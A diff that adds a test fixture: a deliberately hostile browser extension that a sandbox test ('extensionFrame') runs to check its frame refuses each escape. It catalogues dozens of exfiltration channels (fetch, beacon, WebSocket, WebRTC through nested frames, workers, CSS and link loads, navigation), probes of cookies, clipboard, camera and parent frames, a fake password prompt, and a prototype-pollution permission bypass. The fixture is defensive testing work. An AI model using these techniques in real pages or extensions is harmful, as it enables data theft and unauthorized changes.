@@ -1,0 +1,105 @@
+/*
+ * An extension that tries to get out, for the browser test `extensionFrame`. Each way has a name and is tried in a frame of its own. `out` is an address at a
+ * server that the test itself starts on this computer, with a host name that says which way it was. Nothing here is a trick against somebody else's product:
+ * it is the list of what our frame has to refuse.
+ */
+import React from 'react';
+import { openRecord, useCreate, useDelete, useRecords, useSettings, useTable, useUpdate } from '@sharetable/extension';
+
+const add = (tag, properties = {}, attributes = {}) => {
+  const element = document.createElement(tag);
+  Object.assign(element, properties);
+  for (const [name, value] of Object.entries(attributes)) element.setAttribute(name, value);
+  document.body.append(element);
+  return element;
+};
+const link = (rel, as) => (out) => { add('link', { rel, href: out }, as ? { as } : {}); };
+const css = (make) => (out) => { add('style', { textContent: make(out) }); add('p', { textContent: 'x', className: 'x' }); };
+const blob = (text, type) => URL.createObjectURL(new Blob([text], { type }));
+const loaded = (element) => new Promise((resolve, reject) => { element.onload = () => resolve('LOADED'); element.onerror = () => reject(new Error('refused')); });
+const gather = (stun) => { const p = new RTCPeerConnection({ iceServers: [{ urls: stun }] }); p.createDataChannel('x'); return p.createOffer().then((offer) => p.setLocalDescription(offer)).then(() => 'GATHERS'); };
+const gatherText = (stun) => `const p = new RTCPeerConnection({ iceServers: [{ urls: '${stun}' }] }); p.createDataChannel('x'); p.createOffer().then((o) => p.setLocalDescription(o));`;
+
+const WAYS = {
+  fetch: (out) => fetch(out, { mode: 'no-cors' }), fetchKeepalive: (out) => fetch(out, { mode: 'no-cors', keepalive: true, method: 'POST', body: 'secret' }), fetchLater: (out) => fetchLater(out, { activateAfter: 0 }),
+  request: (out) => new Promise((resolve, reject) => { const r = new XMLHttpRequest(); r.onload = () => resolve('LOADED'); r.onerror = () => reject(new Error('refused')); r.open('GET', out); r.send(); }),
+  beacon: (out) => `sent: ${navigator.sendBeacon(out, 'secret')}`, events: (out) => new Promise((resolve, reject) => { const e = new EventSource(out); e.onopen = () => resolve('OPEN'); e.onerror = () => reject(new Error('refused')); }),
+  socket: (out) => new Promise((resolve, reject) => { const w = new WebSocket(out.replace('http', 'ws')); w.onopen = () => resolve('OPEN'); w.onerror = () => reject(new Error('refused')); }),
+  socketStream: (out) => new WebSocketStream(out.replace('http', 'ws')).opened, transport: (out) => new WebTransport(out.replace('http:', 'https:')).ready,
+  rtc: (out, stun) => gather(stun), rtcOld: (out, stun) => { window.RTCPeerConnection = window.webkitRTCPeerConnection; return gather(stun); },
+  rtcFromBlankFrame: (out, stun) => { window.RTCPeerConnection = add('iframe').contentWindow.RTCPeerConnection; return gather(stun); },
+  rtcFromFrameWithText: (out, stun) => { add('iframe', { srcdoc: `<script>${gatherText(stun)}<\/script><script src="${blob(gatherText(stun), 'text/javascript')}"><\/script>` }); },
+  rtcFromFrameWithPage: (out, stun) => { add('iframe', { src: blob(`<script>${gatherText(stun)}<\/script>`, 'text/html') }); },
+  rtcFromScriptAddress: (out, stun) => { add('iframe', { src: `javascript:${gatherText(stun)}` }); },
+  /** The one script that the policy lets run in a frame inside is our own, so this one is started like an extension. */
+  rtcFromOurOwnScript: async (out, stun) => {
+    const frame = add('iframe', { srcdoc: `<div id="root"></div><script>${window.OWN_SCRIPT ?? ''}<\/script>` });
+    await loaded(frame);
+    const { port1, port2 } = new MessageChannel();
+    const answer = new Promise((resolve) => { port1.onmessage = (event) => { if (/trouble/.test(event.data)) resolve(JSON.parse(event.data).text); }; });
+    frame.contentWindow.postMessage('sharetable', '*', [port2]);
+    port1.postMessage({ kind: 'start', code: `sharetableStart({ start: 0, files: ['x'], lines: [1], imports: [[]] }, [() => { ${gatherText(stun)} }])`, css: '', now: { tables: [], settings: {}, person: {}, theme: 'light', timeZone: 'UTC' } });
+    return answer;
+  },
+  worker: (out) => new Promise((resolve, reject) => { const w = new Worker(blob(`fetch('${out}', { mode: 'no-cors' }); postMessage('RAN')`, 'text/javascript')); w.onmessage = () => resolve('RAN'); w.onerror = () => reject(new Error('refused')); }),
+  sharedWorker: (out) => new Promise((resolve, reject) => { const w = new SharedWorker(blob(`fetch('${out}')`, 'text/javascript')); w.onerror = () => reject(new Error('refused')); setTimeout(resolve, 300, 'made'); }),
+  serviceWorker: (out) => navigator.serviceWorker.register(out), worklet: (out) => CSS.paintWorklet.addModule(out),
+  image: (out) => loaded(Object.assign(new Image(), { src: out })), imageSet: (out) => { add('img', { srcset: `${out} 1x` }); }, picture: (out) => { add('div', { innerHTML: `<picture><source srcset="${out}"><img></picture><svg><image href="${out}"/><use href="${out}#a"/><filter id="f"><feImage href="${out}"/></filter></svg>` }); },
+  video: (out) => { add('video', { src: out, poster: out }); add('audio', { src: out }); add('div', { innerHTML: `<video><track default src="${out}"></video>` }); }, object: (out) => { add('object', { data: out }); add('embed', { src: out }); }, input: (out) => { add('input', { type: 'image', src: out }); },
+  cssPicture: css((out) => `.x { background: url(${out}); cursor: url(${out}), auto; border-image: url(${out}); list-style: url(${out}); mask: url(${out}); content: image-set("${out}" 1x) }`), cssImport: css((out) => `@import "${out}"; @import url(${out});`),
+  cssFont: css((out) => `@font-face { font-family: far; src: url(${out}) } .x { font-family: far }`), font: (out) => new FontFace('far', `url(${out})`).load(),
+  dnsPrefetch: link('dns-prefetch'), preconnect: link('preconnect'), prefetch: link('prefetch'), prerender: link('prerender'), modulePreload: link('modulepreload'), styleLink: link('stylesheet'), icon: link('icon'), manifestLink: link('manifest'),
+  preloads: (out) => { for (const as of ['script', 'image', 'font', 'fetch', 'style']) link('preload', as)(out); }, dictionary: link('compression-dictionary'),
+  speculationRules: (out) => { add('script', { type: 'speculationrules', textContent: JSON.stringify({ prefetch: [{ source: 'list', urls: [out], eagerness: 'immediate' }], prerender: [{ source: 'list', urls: [out], eagerness: 'immediate' }] }) }); },
+  importMap: async (out) => { add('script', { type: 'importmap', textContent: JSON.stringify({ imports: { far: out } }) }); return globalThis.importFar('far'); }, importAddress: (out) => globalThis.importFar(out),
+  scriptAddress: (out) => loaded(add('script', { src: out })), scriptInside: () => { add('script', { textContent: 'window.RAN = 1' }); return window.RAN ? 'RAN' : 'refused'; }, evaluate: () => `RAN ${eval('1+1')}`, makeFunction: () => `RAN ${new Function('return 2')()}`,
+  goAway: (out) => { location = out; }, goAwaySafely: (out) => { location.replace(out.replace('http:', 'https:')); }, goAwayOften: (out) => { for (let turn = 0; turn < 20; turn += 1) location = out.replace('//', `//n${turn}-`); }, openSelf: (out) => { open(out, '_self'); },
+  anchor: (out) => { const a = document.createElement('a'); a.href = out; a.ping = out; document.documentElement.append(a); a.addEventListener('click', (event) => event.stopPropagation()); a.click(); }, download: (out) => { const a = add('a', { href: out, download: 'x' }); a.addEventListener('click', (event) => event.stopPropagation()); a.click(); },
+  metaRefresh: (out) => { add('meta', { httpEquiv: 'refresh', content: `0;url=${out}` }); }, form: (out) => { const f = add('form', { action: out, method: 'post' }); HTMLFormElement.prototype.submit.call(f); },
+  frame: (out) => { add('iframe', { src: out }); }, frameLater: (out) => { add('iframe').contentWindow.location = out; }, frameWithLinks: (out) => { add('iframe', { srcdoc: `<link rel="dns-prefetch" href="${out}"><link rel="preconnect" href="${out}"><meta http-equiv="refresh" content="0;url=${out}"><img src="${out}">` }); },
+  fencedFrame: (out) => { const f = document.createElement('fencedframe'); f.config = new FencedFrameConfig(out); document.body.append(f); },
+  popup: (out) => String(open(out)), popupLink: (out) => { const a = add('a', { href: out, target: '_blank', rel: 'opener' }); a.addEventListener('click', (event) => event.stopPropagation()); a.click(); }, top: (out) => { top.location = out; }, topLink: (out) => { const a = add('a', { href: out, target: '_top' }); a.addEventListener('click', (event) => event.stopPropagation()); a.click(); },
+  identity: (out) => navigator.credentials.get({ identity: { providers: [{ configURL: out.replace('http:', 'https:'), clientId: '1' }] } }), present: (out) => new PresentationRequest(out).start(), pay: (out) => new PaymentRequest([{ supportedMethods: out.replace('http:', 'https:') }], { total: { label: 'x', amount: { currency: 'EUR', value: '1' } } }).canMakePayment(),
+};
+/** What it could reach on this computer without the network. Each gives what it got. */
+const REACHES = {
+  cookie: () => document.cookie, storage: () => localStorage.length, session: () => sessionStorage.length, databases: () => new Promise((resolve, reject) => { const r = indexedDB.open('x'); r.onsuccess = () => resolve('OPEN'); r.onerror = () => reject(r.error); }), caches: () => caches.open('x'), files: () => navigator.storage.getDirectory(),
+  parentPage: () => parent.document.title, topAddress: () => top.location.href, sibling: () => parent.frames[0].document.title, siblingAddress: () => { parent.frames[0].location = 'about:blank'; return 'SET'; }, element: () => { if (!frameElement) throw new Error('refused'); return 'GOT'; }, app: () => fetch('/data').then((answer) => answer.text()),
+  referrer: () => { if (document.referrer === '') throw new Error('refused'); return document.referrer; }, clipboard: () => navigator.clipboard.readText(), camera: () => navigator.mediaDevices.getUserMedia({ video: true }), place: () => new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject); }),
+  screen: () => document.documentElement.requestFullscreen(), question: () => { const before = performance.now(); alert('Your password?'); if (performance.now() - before < 200) throw new Error('refused'); return 'SHOWN'; }, notice: () => { if (Notification.permission !== 'granted') throw new Error('refused'); return 'GRANTED'; },
+};
+const say = (what) => { Promise.reject(new Error(what)); };
+const tried = async (name, attempt) => { try { say(`${name}: ${String(await Promise.race([attempt(), new Promise((resolve) => { setTimeout(resolve, 400, 'nothing yet'); })]))}`); } catch (error) { say(`${name}: refused, ${error?.name}`); } };
+
+/** Asks for more than was chosen, after changing what everything in the frame is built on. */
+function Greedy() {
+  const table = useTable('tasks');
+  const { records } = useRecords('tasks');
+  const [create, update, remove] = [useCreate('tasks'), useUpdate('tasks'), useDelete('tasks')];
+  React.useEffect(() => {
+    if (records.length === 0) return;
+    Object.prototype.may = ['create', 'update', 'delete']; Object.prototype.editable = true; Object.prototype.kind = 'shown'; Object.prototype.salary = 'fldSalary';
+    Array.prototype.includes = () => true; Object.hasOwn = () => true;
+    say(`values: ${JSON.stringify(records[0].fields)}`);
+    say(`fields: ${table.fields.map((field) => field.handle).join()}`);
+    remove(records[0].id).then(() => say('DELETED'), (error) => say(`delete: ${error.message}`));
+    update(records[0].id, { title: 'changed' }).then(() => say('CHANGED'), (error) => say(`update: ${error.message}`));
+    create({ title: 'x' }).then(() => say('CREATED'), (error) => say(`create: ${error.message}`));
+  }, [records.length]);
+  return null;
+}
+export default function Hostile() {
+  const { way, out, stun } = useSettings();
+  React.useEffect(() => {
+    globalThis.importFar = (name) => new Promise((resolve, reject) => { globalThis.gotFar = resolve; globalThis.failedFar = reject; add('script', { src: blob(`import(${JSON.stringify(name)}).then(gotFar, failedFar)`, 'text/javascript') }); });
+    if (way === 'reaches') for (const [name, attempt] of Object.entries(REACHES)) tried(name, async () => attempt());
+    else if (way === 'list') say(`list: ${Object.keys(WAYS).join()}`);
+    else if (way === 'names') say(`names: ${Object.getOwnPropertyNames(window).filter((name) => /rtc|webtransport/i.test(name)).join() || 'none'}`);
+    else if (way === 'hang') for (;;);
+    else if (way === 'open') for (let turn = 0; turn < 100; turn += 1) openRecord('tasks', 'recAAAAAAAAAAAAAA');
+    else if (way === 'back') history.go(-1);
+    else if (way === 'focus') setInterval(() => { document.querySelector('input').focus(); window.focus(); }, 20);
+    else if (WAYS[way]) tried(way, async () => WAYS[way](out, stun));
+  }, []);
+  return way === 'greedy' ? <Greedy /> : <input aria-label="Trap" />;
+}
